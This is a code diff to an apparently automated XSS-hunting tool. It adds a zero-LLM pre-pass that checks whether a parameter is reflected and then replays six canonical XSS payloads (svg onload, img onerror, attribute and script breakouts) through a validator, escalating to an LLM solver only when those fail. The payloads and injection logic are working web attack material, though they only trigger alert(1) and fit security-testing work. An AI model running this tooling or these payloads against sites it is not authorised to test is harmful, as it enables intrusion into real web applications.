@@ -54,6 +54,53 @@ def build_objectives(url: str, surface: dict) -> list[dict]:
     return [{"kind": "xss", "url": url, "param": p} for p in params]
 
 
+import xss_validator  # noqa: E402
+
+# Canonical context-covering candidates for the deterministic pre-pass.
+# Cheap: each is one validator replay, zero LLM tokens.
+DET_PASS_PAYLOADS = [
+    "<svg onload=alert(1)>",
+    "<img src=x onerror=alert(1)>",
+    '" autofocus onfocus=alert(1) x="',
+    "';alert(1);//",
+    "</script><svg onload=alert(1)>",
+    "<details open ontoggle=alert(1)>",
+]
+
+
+def deterministic_pass(obj: dict) -> dict:
+    """Zero-LLM pre-pass: probe reflection, then replay canonical payloads
+    through the independent validator. Returns confirmed evidence or the
+    reflection knowledge that seeds the LLM escalation."""
+    import secrets
+    param, url = obj["param"], obj["url"]
+    marker = f"detp{secrets.token_hex(3)}<>\"'"
+    probe = xss_validator._inject(url, param, marker)
+    knowledge = {"param": param, "reflected": False, "context": ""}
+    try:
+        status, body = xss_validator._fetch(probe)
+        idx = body.find(marker)
+        if idx != -1:
+            knowledge["reflected"] = True
+            knowledge["context"] = body[max(0, idx - 100): idx].strip()[-100:]
+    except Exception as e:
+        knowledge["error"] = str(e)
+        return {"confirmed": None, "knowledge": knowledge}
+
+    if not knowledge["reflected"]:
+        return {"confirmed": None, "knowledge": knowledge}
+
+    for payload in DET_PASS_PAYLOADS:
+        ev = {"url": url, "param": param, "payload": payload}
+        verdict = xss_validator.validate_xss(ev)
+        if verdict["verdict"] == "confirmed":
+            return {"confirmed": {**ev, "proof_level": verdict["level"] + " (det-pass)",
+                                  "reason": verdict["reason"], "poc": verdict.get("poc_url")},
+                    "knowledge": knowledge}
+    knowledge["note"] = "reflected verbatim but canonical payloads neutralized — filter active"
+    return {"confirmed": None, "knowledge": knowledge}
+
+
 def solve_objective(obj: dict, llm: LLMClient, base_host: str) -> dict:
     solver = XssSolver(obj, llm, obj["url"], allow_hosts={base_host})
     res = solver.run()
@@ -63,6 +110,7 @@ def solve_objective(obj: dict, llm: LLMClient, base_host: str) -> dict:
         "status": res.status,
         "iterations": res.iterations,
         "evidence": res.evidence,
+        "solver": "llm",
     }
 
 
@@ -82,9 +130,9 @@ def main():
     print(f"url={args.url}  model={args.llm_model}")
     print("=" * 72)
 
-    if not llm.available():
-        print("!! LLM backend unreachable — check --llm-url")
-        sys.exit(2)
+    llm_up = llm.available()
+    if not llm_up:
+        print("!! LLM backend unreachable — deterministic pass only, no escalation")
 
     print("\n[1/4] DISCOVERY — mapping injectable surface ...")
     surface = discover_surface(args.url)
@@ -101,16 +149,30 @@ def main():
                   open(args.out, "w"), indent=2)
         sys.exit(0)
 
-    print("\n[3/4] SOLVE — spawning fresh solvers ...")
+    print("\n[3/4] SOLVE — deterministic pre-pass first, LLM only on exhaustion ...")
     t0 = time.time()
     results = []
-    with ThreadPoolExecutor(max_workers=min(4, len(objectives))) as pool:
-        futs = {pool.submit(solve_objective, o, llm, base_host): o for o in objectives}
-        for fut in as_completed(futs):
-            r = fut.result()
-            results.append(r)
-            mark = "🚨" if r["status"] == "confirmed" else "  "
-            print(f"{mark} {r['objective']}  → {r['status']} ({r['iterations']} iter)")
+    need_llm = []
+    for o in objectives:
+        det = deterministic_pass(o)
+        label = f"{o['url']} [param={o['param']}]"
+        if det["confirmed"]:
+            results.append({"objective": label, "kind": o["kind"], "status": "confirmed",
+                            "iterations": 0, "evidence": det["confirmed"], "solver": "deterministic"})
+            print(f"🚨 {label}  → confirmed (deterministic, 0 LLM tokens)")
+        else:
+            o["seed_knowledge"] = json.dumps(det["knowledge"])
+            need_llm.append(o)
+            print(f"   {label}  → pre-pass inconclusive — escalating to LLM")
+
+    if need_llm and llm_up:
+        with ThreadPoolExecutor(max_workers=min(4, len(need_llm))) as pool:
+            futs = {pool.submit(solve_objective, o, llm, base_host): o for o in need_llm}
+            for fut in as_completed(futs):
+                r = fut.result()
+                results.append(r)
+                mark = "🚨" if r["status"] == "confirmed" else "  "
+                print(f"{mark} {r['objective']}  → {r['status']} ({r['iterations']} iter, llm)")
 
     confirmed = [r["evidence"] for r in results if r["status"] == "confirmed" and r["evidence"]]
     report = {
